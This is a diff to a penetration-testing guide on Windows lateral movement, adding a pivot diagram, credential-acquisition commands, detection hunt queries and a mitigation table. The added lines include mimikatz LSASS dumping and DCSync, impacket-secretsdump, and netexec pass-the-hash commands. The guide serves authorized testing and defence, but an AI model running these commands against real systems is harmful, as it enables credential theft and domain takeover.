@@ -2,9 +2,16 @@
 
 Move from one host or account to another only when it is in scope and necessary to demonstrate impact. Every Windows lateral movement technique abuses a legitimate remote management or software distribution channel.
 
+```text
+Compromised WS01 (foothold)
+├── [SMB / PsExec] ---> WS02 (workstation lateral)
+├── [WMI / WinRM]  ---> SRV01 (server lateral)
+└── [RDP / DCOM]   ---> DC01 (Domain Controller)
+```
+
 ---
 
-## Credential Material Types
+## Credential Material Types & Acquisition
 
 | Material | What It Is | Lateral Movement Support |
 |---|---|---|
@@ -12,6 +19,19 @@ Move from one host or account to another only when it is in scope and necessary 
 | NTLM hash | `MD4(UTF16LE(password))` | Pass-the-Hash (SMB, WMI, WinRM, MSSQL, DCOM, RDP Restricted Admin) |
 | Kerberos TGT / TGS | Ticket Granting Ticket / Service Ticket | Pass-the-Ticket (`KRB5CCNAME`, `Rubeus ptt`) |
 | AES256 / AES128 key | Kerberos long-term key | Overpass-the-Hash (`impacket-getTGT -aesKey`) |
+
+```cmd
+:: From LSASS (requires local admin / SYSTEM)
+mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+
+:: DCSync (requires DA or DCSync rights)
+mimikatz.exe "lsadump::dcsync /domain:<DOMAIN> /all /csv" exit
+```
+
+```bash
+# DCSync from Linux (see windows-privesc/credential-dumping.md for full methods)
+impacket-secretsdump '<DOMAIN>/<USERNAME>:<PASSWORD>@<DC_IP>'
+```
 
 ---
 
@@ -22,10 +42,8 @@ Move from one host or account to another only when it is in scope and necessary 
 nxc smb <TARGET_IP> -u '<USERNAME>' -H '<NT_HASH>'
 nxc smb <SUBNET>/24 -u '<USERNAME>' -H '<NT_HASH>'
 
-# 2. Check open management ports
+# 2. Check open management ports & Defender status
 nmap -p 22,135,139,445,3389,5985,5986 <TARGET_IP>
-
-# 3. Check Defender / AV status (if session already exists)
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -x 'powershell Get-MpComputerStatus'
 ```
 
@@ -62,11 +80,36 @@ nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -x 'powershell Get-MpCompute
 | `4778` / `4779` | RDP session connect / disconnect | RDP |
 | Sysmon `1` / `3` | Process creation / Network connection | All |
 
-### Key Mitigations
+### Detection Queries (Key Hunts)
 
-- Block `TCP 445` between workstations via Windows Firewall; enforce LAPS for unique local admin passwords.
-- Enable **Protected Users**, **Credential Guard**, and **Network Level Authentication (NLA)**; disable Restricted Admin Mode when not needed.
-- Restrict WinRM/WMI/DCOM to jump hosts, force WSUS over HTTPS with signed updates, and enforce SSH key-only auth.
+```powershell
+# Hunt for PsExec (service PSEXESVC installed)
+Get-WinEvent -LogName System | Where-Object { $_.Id -eq 7045 -and $_.Message -match 'PSEXESVC' }
+
+# Hunt for WMI lateral movement (WmiPrvSE spawning children)
+Get-WinEvent -LogName Security | Where-Object { $_.Id -eq 4688 -and $_.Message -match 'WmiPrvSE' }
+
+# Hunt for Pass-the-Hash (Logon Type 3 with NTLM)
+Get-WinEvent -LogName Security | Where-Object { $_.Id -eq 4624 -and $_.Message -match 'NTLM' }
+
+# Hunt for RDP lateral movement
+Get-WinEvent -LogName 'Microsoft-Windows-TerminalServices-LocalSessionManager/Operational' |
+    Where-Object { $_.Id -in @(21, 25) }
+```
+
+### Mitigations & Network Controls
+
+| Attack | Mitigation |
+|---|---|
+| **PsExec / SMB exec** | Disable admin shares (`AutoShareWks=0`); block `TCP 445` between workstations via GPO Firewall |
+| **Pass-the-Hash** | Enable **Protected Users** group, **Credential Guard** (VBS), and **LAPS**; disable NTLM where possible |
+| **WMI** | Restrict WMI namespace permissions; firewall port `135` |
+| **WinRM** | Disable WinRM on workstations; restrict via GPO to jump hosts |
+| **DCOM** | Restrict DCOM permissions via Component Services; firewall port `135` |
+| **RDP** | Enforce Network Level Authentication (NLA); disable Restricted Admin Mode |
+| **WSUS HTTP** | Force WSUS over HTTPS and require update signing |
+| **RMM tools** | Rotate RMM credentials; monitor unexpected deployment activity |
+| **SSH** | Enforce key-based auth only; disable password auth |
 
 ---
 
